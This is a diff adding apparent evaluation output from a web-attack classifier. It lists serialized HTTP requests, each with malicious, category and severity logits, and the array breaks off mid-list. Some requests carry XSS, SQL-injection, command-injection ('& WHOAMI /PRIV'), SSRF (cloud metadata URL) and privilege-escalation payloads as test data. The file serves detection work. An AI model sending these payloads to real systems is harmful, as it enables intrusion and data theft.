@@ -1,0 +1,1109 @@
+{
+ "model": "m17-1024",
+ "cases": [
+  {
+   "state": "method: POST\nroute: /api/import\npath: /api/import\nquery: {}\nbody: {\"id\":\"576\",\"note\":\"<a href=\\\"jav\\tascript:alert(1)\\\">x</a>\",\"qty\":\"4\"}\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8; content-type=application/json; host=www.example.com; referer=<a href=\"jav&; user-agent=Mozilla/5.0 (Linux; Android 13; Pixel 7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Mobile Safari/537.36\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=27 user_per_min=0 route_per_min=624 failed_auth_15m=0\ncrs: score=11 rules=941100,941160,941110\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 301,
+   "malicious_logit": 11.042764663696289,
+   "category_logits": [
+    -1.7496167421340942,
+    -2.193817138671875,
+    10.49765682220459,
+    0.6179559230804443,
+    -2.931786060333252,
+    -0.7834816575050354,
+    -3.184541940689087,
+    -3.307180881500244,
+    -4.306537628173828
+   ],
+   "severity_logits": [
+    -1.0755109786987305,
+    1.9152939319610596,
+    2.9164464473724365,
+    1.8638432025909424,
+    -1.2637879848480225
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /api/products/{id}\npath: /api/products/4768\nquery: {\"id\":\"& WHOAMI /PRIV\"}\nbody: null\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8; accept-encoding=gzip, deflate, br; accept-language=en-GB,en;q=0.9; host=127.0.0.1:8080; referer=android-app://com.slack/; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 [LinkedInApp]/9.29.2346\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=15 user_per_min=0 route_per_min=15 failed_auth_15m=0\ncrs: score=5 rules=932236\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 314,
+   "malicious_logit": 12.158828735351562,
+   "category_logits": [
+    -2.8843064308166504,
+    -0.8136718273162842,
+    -2.5295369625091553,
+    11.066197395324707,
+    -1.7321431636810303,
+    -0.29958611726760864,
+    -6.1754961013793945,
+    -6.82335090637207,
+    -3.3516581058502197
+   ],
+   "severity_logits": [
+    -3.6060941219329834,
+    -0.690161943435669,
+    2.612147331237793,
+    3.852509021759033,
+    3.108797550201416
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /search\npath: /search\nquery: {}\nbody: null\nheaders: accept=*/*; accept-encoding=gzip, deflate, br; accept-language=de-DE,de;q=0.9,en;q=0.8; host=api.example.com; user-agent=Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:143.0) Gecko/20100101 Firefox/143.0\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=22 user_per_min=0 route_per_min=96 failed_auth_15m=0\ncrs: score=5 rules=942100\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 230,
+   "malicious_logit": -10.775826454162598,
+   "category_logits": [
+    10.433706283569336,
+    -1.9053916931152344,
+    -2.944631576538086,
+    -0.7178991436958313,
+    -2.378159523010254,
+    -2.905147075653076,
+    -7.574529647827148,
+    -6.322597503662109,
+    -6.58934211730957
+   ],
+   "severity_logits": [
+    3.837322235107422,
+    2.8287808895111084,
+    -0.24944764375686646,
+    -5.318443298339844,
+    -7.195169448852539
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /search\npath: /search\nquery: {\"id\":\"<details\\tontoggle=prompt(1)\\topen>\"}\nbody: null\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8; accept-encoding=gzip, deflate, br; accept-language=es-ES,es;q=0.9,en;q=0.7; host=api.example.com; referer=<details\tontoggle=prompt(1)\topen>; user-agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=6 user_per_min=0 route_per_min=211 failed_auth_15m=0\ncrs: score=5 rules=941390\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 313,
+   "malicious_logit": 11.480823516845703,
+   "category_logits": [
+    -1.9102399349212646,
+    -2.0143539905548096,
+    9.800674438476562,
+    1.0552897453308105,
+    -2.7939767837524414,
+    -0.37645554542541504,
+    -3.6523542404174805,
+    -3.843967914581299,
+    -4.23581600189209
+   ],
+   "severity_logits": [
+    -1.1357711553573608,
+    1.946604609489441,
+    2.974494218826294,
+    1.986413598060608,
+    -1.1709020137786865
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/orders\npath: /api/orders\nquery: {}\nbody: {\"id\":\"460\",\"note\":\"kitchen watch\",\"qty\":\"4\"}\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8; accept-encoding=gzip, deflate, br, zstd; accept-language=en; content-type=application/json; host=example.co.uk; referer=https://example.co.uk/; user-agent=Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.3 Safari/605.1.15\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=12 user_per_min=0 route_per_min=82 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 303,
+   "malicious_logit": -11.325390815734863,
+   "category_logits": [
+    11.009862899780273,
+    -1.7114243507385254,
+    -2.7551143169403076,
+    -1.568968653678894,
+    -2.530022144317627,
+    -2.9803402423858643,
+    -7.593496799468994,
+    -6.44359016418457,
+    -5.675171375274658
+   ],
+   "severity_logits": [
+    3.824688673019409,
+    2.8181512355804443,
+    -0.36877214908599854,
+    -5.32991886138916,
+    -7.197142601013184
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /admin/users\npath: /admin/users\nquery: {}\nbody: null\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8; accept-encoding=gzip, deflate, br, zstd; accept-language=en-GB,en;q=0.9; host=shop.example; referer=https://shop.example/; user-agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:145.0) Gecko/20100101 Firefox/145.0\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=21 user_per_min=0 route_per_min=1042 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 263,
+   "malicious_logit": -10.095705032348633,
+   "category_logits": [
+    9.645312309265137,
+    -1.786848783493042,
+    -2.7874460220336914,
+    -0.9078129529953003,
+    -2.2574589252471924,
+    -3.0617032051086426,
+    -7.5038838386535645,
+    -6.0565185546875,
+    -6.67119836807251
+   ],
+   "severity_logits": [
+    3.7352776527404785,
+    2.743307590484619,
+    -0.4091276228427887,
+    -5.0751776695251465,
+    -6.679599761962891
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/orders\npath: /api/orders\nquery: {}\nbody: {\"comment\":\"x\",\"id\":\"95\",\"qty\":\"4\",\"role\":\"admin\"}\nheaders: accept=application/json; accept-encoding=gzip, deflate, br, zstd; accept-language=en; content-type=application/json; host=example.co.uk; user-agent=Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7; rv:118.0) Gecko/20100101 Firefox/118.0\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=2 user_per_min=0 route_per_min=2096 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 248,
+   "malicious_logit": 9.96663761138916,
+   "category_logits": [
+    -0.6521692276000977,
+    -1.5156551599502563,
+    -1.463639259338379,
+    -0.6853744983673096,
+    -1.9779927730560303,
+    0.66722172498703,
+    -1.1767715215682983,
+    -1.4516044855117798,
+    12.069904327392578
+   ],
+   "severity_logits": [
+    -0.8421364426612854,
+    2.0935959815979004,
+    3.1204676628112793,
+    2.1562771797180176,
+    -0.7171636819839478
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /auth/login\npath: /auth/login\nquery: {}\nbody: {\"email\":\"<email>\",\"pass\":\"<secret len=18 class=mixed>\",\"remember_me\":\"on\"}\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8; accept-encoding=gzip, deflate, br, zstd; accept-language=en-GB,en;q=0.9; content-type=application/json; host=store.example.org; origin=https://store.example.org; referer=https://store.example.org/products; user-agent=Mozilla/5.0 (X11; Linux x86_64; rv:137.0) Gecko/20100101 Firefox/137.0\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=198 user_per_min=0 route_per_min=2655 failed_auth_15m=167\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 317,
+   "malicious_logit": 10.53551959991455,
+   "category_logits": [
+    -1.9270257949829102,
+    0.6927237510681152,
+    -0.4735237658023834,
+    -0.9115648865699768,
+    -1.2839332818984985,
+    -0.6188472509384155,
+    12.580131530761719,
+    -2.0811970233917236,
+    -2.4556427001953125
+   ],
+   "severity_logits": [
+    -1.4986258745193481,
+    1.5999250411987305,
+    2.6342949867248535,
+    1.5557345151901245,
+    -1.4799625873565674
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/import\npath: /api/import\nquery: {}\nbody: {\"id\":\"529\",\"qty\":\"2\",\"url\":\"http://abc123.oast.test/\"}\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8; accept-encoding=gzip, deflate, br, zstd; accept-language=fr-FR,fr;q=0.9; content-type=application/json; host=shop.example; referer=http://abc123.oast.test/; user-agent=Mozilla/5.0 (Linux; Android 11; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/142.0.0.0 Mobile Safari/537.36\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=25 user_per_min=0 route_per_min=74 failed_auth_15m=0\ncrs: score=8 rules=934100,931130\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=2 null_bytes=false control_chars=false oversize=false",
+   "tokens": 321,
+   "malicious_logit": 9.839763641357422,
+   "category_logits": [
+    -1.4414398670196533,
+    -2.497011661529541,
+    -1.1027785539627075,
+    -0.04266071319580078,
+    -1.9934905767440796,
+    10.986896514892578,
+    -5.5338263511657715,
+    -3.185946226119995,
+    -3.6580538749694824
+   ],
+   "severity_logits": [
+    0.2457442283630371,
+    2.109642744064331,
+    2.0828280448913574,
+    0.4353999197483063,
+    -2.183181047439575
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/v1/auth/login\npath: /api/v1/auth/login\nquery: {}\nbody: {\"csrf_token\":\"<secret len=32 class=alnum>\",\"login\":\"<email>\",\"pass\":\"<secret len=17 class=mixed>\"}\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8; accept-encoding=gzip, deflate, br, zstd; accept-language=fr-FR,fr;q=0.9; content-type=application/x-www-form-urlencoded; host=localhost:8080; origin=http://localhost:8080; referer=http://localhost:8080/cart; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 Safari Line/13.16.0\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=2 user_per_min=0 route_per_min=112 failed_auth_15m=1\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 354,
+   "malicious_logit": -9.91190242767334,
+   "category_logits": [
+    9.712733268737793,
+    -1.6523520946502686,
+    -2.721592903137207,
+    -0.7807371020317078,
+    -2.168064594268799,
+    -2.8137729167938232,
+    -7.576172828674316,
+    -6.593684196472168,
+    -6.6150054931640625
+   ],
+   "severity_logits": [
+    3.6484246253967285,
+    2.63114595413208,
+    -0.3154272139072418,
+    -4.7921295166015625,
+    -6.599086761474609
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /search\npath: /search\nquery: {}\nbody: null\nheaders: accept=*/*; accept-language=en; host=shop.example; referer=https://yandex.com/; user-agent=Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/111.0.0.0 Safari/537.36\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=16 user_per_min=0 route_per_min=4424 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 224,
+   "malicious_logit": -11.744462013244629,
+   "category_logits": [
+    11.354938507080078,
+    -1.9995930194854736,
+    -3.1089773178100586,
+    -1.2576587200164795,
+    -2.590397834777832,
+    -3.052725315093994,
+    -7.435540199279785,
+    -6.2958526611328125,
+    -6.3509321212768555
+   ],
+   "severity_logits": [
+    3.8309326171875,
+    2.832871198654175,
+    -0.25895607471466064,
+    -5.533406734466553,
+    -7.600142478942871
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /account/login\npath: /account/login\nquery: {}\nbody: {\"login\":\"<email>\",\"pwd\":\"<secret len=14 class=mixed>\"}\nheaders: accept=*/*; accept-encoding=gzip, deflate, br, zstd; accept-language=de-DE,de;q=0.9,en;q=0.8; content-type=application/x-www-form-urlencoded; host=store.example.org; origin=https://store.example.org; referer=https://store.example.org/cart; user-agent=Mozilla/5.0 (X11; Fedora; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.0.0 Safari/537.36\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=5 user_per_min=0 route_per_min=492 failed_auth_15m=2\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 305,
+   "malicious_logit": -10.721208572387695,
+   "category_logits": [
+    10.709280014038086,
+    -1.8401933908462524,
+    -3.0176305770874023,
+    -1.071120023727417,
+    -1.9897278547286987,
+    -3.003892660140991,
+    -7.401731967926025,
+    -6.48919677734375,
+    -6.37751579284668
+   ],
+   "severity_logits": [
+    3.7938380241394043,
+    2.776775360107422,
+    -0.2207069993019104,
+    -5.132640361785889,
+    -7.149590969085693
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /api/products/{id}\npath: /api/products/94651\nquery: {}\nbody: null\nheaders: accept=text/html,application/json; host=api.example.com; user-agent=Go-http-client/1.1\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=182 user_per_min=0 route_per_min=2734 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 182,
+   "malicious_logit": 10.032707214355469,
+   "category_logits": [
+    -0.13298046588897705,
+    -2.227919340133667,
+    -0.5518901348114014,
+    -1.5945837497711182,
+    -2.630401134490967,
+    -0.508650004863739,
+    -3.7533276081085205,
+    12.531045913696289,
+    -0.9554501175880432
+   ],
+   "severity_logits": [
+    1.9522597789764404,
+    3.0277092456817627,
+    1.9553077220916748,
+    -1.118082046508789,
+    -4.629563808441162
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /login\npath: /login\nquery: {}\nbody: {\"pass\":\"<secret len=12 class=mixed>\",\"username\":\"<email>\"}\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8; accept-encoding=gzip, deflate, br; accept-language=de-DE,de;q=0.9,en;q=0.8; content-type=application/x-www-form-urlencoded; host=localhost:8080; origin=http://localhost:8080; referer=http://localhost:8080/; user-agent=Mozilla/5.0 (Linux; Android 13; Pixel 8 Pro) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Mobile Safari/537.36\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=6 user_per_min=0 route_per_min=127 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 314,
+   "malicious_logit": -10.732556343078613,
+   "category_logits": [
+    10.294259071350098,
+    -1.923522710800171,
+    -2.883342742919922,
+    -0.8775954842567444,
+    -2.071516275405884,
+    -2.7778396606445312,
+    -7.755545616149902,
+    -6.773043632507324,
+    -6.505062103271484
+   ],
+   "severity_logits": [
+    3.6769332885742188,
+    2.664283275604248,
+    -0.34283310174942017,
+    -5.1258463859558105,
+    -7.02410888671875
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /search\npath: /search\nquery: {\"id\":\"<p/**/contenteditable/**/onbeforeinput=alert(1)>edit/**/me</p>\",\"page\":\"5\"}\nbody: null\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8; accept-encoding=gzip, deflate, br; accept-language=en-AU,en;q=0.8; host=shop.example; user-agent=Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=0 user_per_min=0 route_per_min=60 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 295,
+   "malicious_logit": 10.834525108337402,
+   "category_logits": [
+    -1.588879108428955,
+    -2.1815662384033203,
+    10.279153823852539,
+    1.2847459316253662,
+    -3.255739688873291,
+    -0.8577963709831238,
+    -4.001103401184082,
+    -3.298722743988037,
+    -4.396857738494873
+   ],
+   "severity_logits": [
+    -1.143181324005127,
+    1.8609561920166016,
+    2.8730921745300293,
+    1.889810562133789,
+    -1.1610966920852661
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /api/orders/{id}\npath: /api/orders/527\nquery: {\"page\":\"1\",\"url\":\"O'Brien and sons\"}\nbody: null\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8; accept-language=ja-JP,ja;q=0.9; host=store.example.org; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 [LinkedInApp]/9.31.7132\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=27 user_per_min=0 route_per_min=12 failed_auth_15m=0\ncrs: score=3 rules=942100\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 275,
+   "malicious_logit": -11.376569747924805,
+   "category_logits": [
+    10.992206573486328,
+    -1.7749311923980713,
+    -2.8609962463378906,
+    -1.2305506467819214,
+    -2.169490337371826,
+    -2.896503210067749,
+    -7.53480339050293,
+    -6.758060455322266,
+    -6.5008625984191895
+   ],
+   "severity_logits": [
+    3.6859703063964844,
+    2.681262493133545,
+    -0.4194437265396118,
+    -5.3286848068237305,
+    -7.303316593170166
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /api/products/{id}\npath: /api/products/20639\nquery: {}\nbody: null\nheaders: accept=*/*; host=store.example.org; user-agent=okhttp/4.12\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=494 user_per_min=0 route_per_min=1903 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 173,
+   "malicious_logit": 9.866905212402344,
+   "category_logits": [
+    -0.02266552299261093,
+    -2.3686399459838867,
+    -0.7131491303443909,
+    -1.5423333644866943,
+    -2.456618070602417,
+    -0.5871546268463135,
+    -3.8492767810821533,
+    12.325308799743652,
+    -1.008533000946045
+   ],
+   "severity_logits": [
+    1.9825431108474731,
+    3.0033228397369385,
+    1.9593019485473633,
+    -1.0905293226242065,
+    -4.686585903167725
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /api/products/{id}\npath: /api/products/53094\nquery: {}\nbody: null\nheaders: accept=text/html,application/json; host=www.example.com; user-agent=python-requests/2.32\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=109 user_per_min=0 route_per_min=2368 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 180,
+   "malicious_logit": 9.829801559448242,
+   "category_logits": [
+    -0.0022898614406585693,
+    -2.314182996749878,
+    -0.6728900074958801,
+    -1.641289472579956,
+    -2.526978015899658,
+    -0.5849192142486572,
+    -3.680724620819092,
+    12.76998519897461,
+    -0.9601126909255981
+   ],
+   "severity_logits": [
+    1.969255805015564,
+    2.985912799835205,
+    1.9261870384216309,
+    -1.2016229629516602,
+    -4.699141502380371
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /admin/users\npath: /admin/users\nquery: {\"name\":\"45% off bag (was $55)\",\"page\":\"3\"}\nbody: null\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8; accept-encoding=gzip, deflate, br, zstd; accept-language=es-ES,es;q=0.9,en;q=0.7; host=store.example.org; referer=https://search.brave.com/; user-agent=Mozilla/5.0 (X11; Ubuntu; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=17 user_per_min=0 route_per_min=65 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 302,
+   "malicious_logit": -11.458072662353516,
+   "category_logits": [
+    11.323568344116211,
+    -1.9338312149047852,
+    -3.0610687732696533,
+    -1.1291157007217407,
+    -2.256974220275879,
+    -2.852248191833496,
+    -7.6417670249938965,
+    -6.88192081451416,
+    -6.550806522369385
+   ],
+   "severity_logits": [
+    3.720625162124634,
+    2.715355157852173,
+    -0.3564782440662384,
+    -5.4225006103515625,
+    -7.522234916687012
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/profile\npath: /api/profile\nquery: {}\nbody: {\"address\":\"2026-04-06\",\"id\":\"174\",\"qty\":\"3\"}\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8; accept-encoding=gzip, deflate, br; content-type=application/json; host=10.0.0.12; referer=https://mail.yahoo.com/; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 16_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.2 Mobile/15E148 Safari/604.1\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=22 user_per_min=0 route_per_min=34 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=false",
+   "tokens": 301,
+   "malicious_logit": -11.418785095214844,
+   "category_logits": [
+    10.984676361083984,
+    -1.9507880210876465,
+    -3.007725238800049,
+    -1.3946211338043213,
+    -2.7104249000549316,
+    -2.9195268154144287,
+    -7.351945877075195,
+    -6.4169230461120605,
+    -6.3783674240112305
+   ],
+   "severity_logits": [
+    3.8558108806610107,
+    2.811034679412842,
+    -0.37055784463882446,
+    -5.4846320152282715,
+    -7.53619909286499
+   ]
+  },
+  {
+   "state": "method: GET\nroute: /api/orders/{id}\npath: /api/orders/1721\nquery: {\"page\":\"4\",\"url\":\"http://metadata.google.internal/computeMetadata/v1/\"}\nbody: null\nheaders: accept=text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8; accept-encoding=gzip, deflate, br, zstd; accept-language=en-AU,en;q=0.8; host=example.co.uk; referer=http://metadata.google.internal/computeMetadata/v1/; user-agent=Mozilla/5.0 (Linux; Android 13; Pixel 8 Pro) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Mobile Safari/537.36\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=4 user_per_min=0 route_per_min=1573 failed_auth_15m=0\ncrs: score=6 rules=934100,931130\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 327,
+   "malicious_logit": 10.761674880981445,
+   "category_logits": [
+    -3.066340446472168,
+    -2.4153358936309814,
+    -1.7332693338394165,
+    -0.196653813123703,
+    -2.5441558361053467,
+    12.328075408935547,
+    -2.7837064266204834,
+    -3.7467806339263916,
+    -1.6212342977523804
+   ],
+   "severity_logits": [
+    -1.9754542112350464,
+    0.9322483539581299,
+    2.7999179363250732,
+    2.811976194381714,
+    1.0022404193878174
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /signin\npath: /signin\nquery: {}\nbody: {\"csrf_token\":\"<secret len=32 class=alnum>\",\"login\":\"benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text \\\" OR \\\"\\\"=\\\"\",\"pwd\":\"<secret len=9 class=mixed>\"}\nheaders: accept=application/json; content-type=application/x-www-form-urlencoded; host=shop.example; user-agent=Scrapy/2.11\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=12 user_per_min=0 route_per_min=118 failed_auth_15m=3\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 247,
+   "malicious_logit": 3.817582368850708,
+   "category_logits": [
+    0.509540319442749,
+    4.035104751586914,
+    0.9364075064659119,
+    2.6716713905334473,
+    -1.6101675033569336,
+    -2.167695999145508,
+    -5.928108215332031,
+    -5.805798530578613,
+    -5.115776538848877
+   ],
+   "severity_logits": [
+    -0.6464229226112366,
+    0.27998900413513184,
+    1.0843318700790405,
+    0.9700772166252136,
+    -0.3697095513343811
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /contact\npath: /contact\nquery: {}\nbody: {\"message\":\"cotton | red | garden\",\"name\":\"O'Neil and sons\"}\nheaders: accept=application/json; accept-encoding=gzip, deflate, br; accept-language=de-DE,de;q=0.9,en;q=0.8; content-type=application/x-www-form-urlencoded; host=127.0.0.1:8080; referer=http://127.0.0.1:8080/blog/news; user-agent=Mozilla/5.0 (Linux; Android 12; Pixel 7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36\nsession: authenticated=true role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=20 user_per_min=0 route_per_min=80 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 295,
+   "malicious_logit": -11.458808898925781,
+   "category_logits": [
+    11.586392402648926,
+    -1.9773515462875366,
+    -2.955742597579956,
+    -1.2219524383544922,
+    -2.233757734298706,
+    -2.929396867752075,
+    -7.508646011352539,
+    -7.262380599975586,
+    -6.56192684173584
+   ],
+   "severity_logits": [
+    3.7406890392303467,
+    2.730536937713623,
+    -0.3235991299152374,
+    -5.411553382873535,
+    -7.471726894378662
+   ]
+  },
+  {
